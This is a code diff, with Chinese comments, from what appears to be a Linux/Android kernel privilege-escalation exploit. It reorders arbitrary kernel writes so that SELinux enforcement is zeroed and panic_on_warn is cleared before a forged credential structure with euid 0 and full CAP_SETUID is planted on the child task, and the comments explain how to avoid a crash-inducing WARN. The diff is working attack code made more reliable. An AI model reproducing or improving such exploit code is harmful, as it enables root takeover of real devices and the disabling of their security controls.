@@ -2082,20 +2082,45 @@ int main(int argc, char **argv)
          * target; the fake cred's full CAP_SETUID and euid 0 make that
          * irrelevant for the fork/exec handoff.
          */
-        if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                        raw, &fc))
-            park_forever("fake cred write failed");
         if (!g_slide)
             park_forever("no KASLR slide");
-        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
-             SELINUX_STATE_STATIC + g_slide);
+        /*
+         * 顺序是关键，不能调换：
+         *
+         *   ① selinux 清零  —— 关掉 enforcing，后面才能在 shell 域读 sysctl
+         *   ② panic_on_warn —— 必须**早于** fake cred。
+         *      fake cred 的 payload 把 parent 写成 node 自身（pc == node），
+         *      这是唯一能让 timerqueue 清理循环自然结束的形状，代价是
+         *      timerqueue_del 开头的 WARN_ON_ONCE(RB_EMPTY_NODE) 一定会触发。
+         *      panic_on_warn=1 时那一下当场 panic —— 实测就是日志停在
+         *      "cred writes landed, waking child" 之后重启。
+         *   ③ fake cred —— 叠在 node 上，把 task->cred 指过去
+         *   ④ uid/euid 修补 —— rb_erase 会用 target 弄脏 uid/gid
+         *
+         * 原来的顺序是 fake_cred 最先，等于在 panic_on_warn 还开着的时候就
+         * 去踩那个 WARN，必然重启。
+         */
         if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
                         "selinux", raw, NULL))
             park_forever("selinux write failed");
-        if (read_panic_on_warn() != 0 &&
-            stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                        "panic_on_warn", raw, NULL))
-            park_forever("panic_on_warn write failed");
+        /*
+         * 读不到（shell 域没有 /proc/sys/kernel/panic_on_warn 权限）时按
+         * "可能是开的"处理，照样清零 —— 清零一个本来就是 0 的 sysctl 无害，
+         * 但漏清一个 1 就是必崩。
+         */
+        {
+            int pow = read_panic_on_warn();
+
+            if (pow != 0 &&
+                stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
+                            "panic_on_warn", raw, NULL))
+                park_forever("panic_on_warn write failed");
+        }
+        if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
+                        raw, &fc))
+            park_forever("fake cred write failed");
+        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
+             SELINUX_STATE_STATIC + g_slide);
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
             park_forever("fake uid fix failed");
         if (CRED_UID_OFF == 4 &&
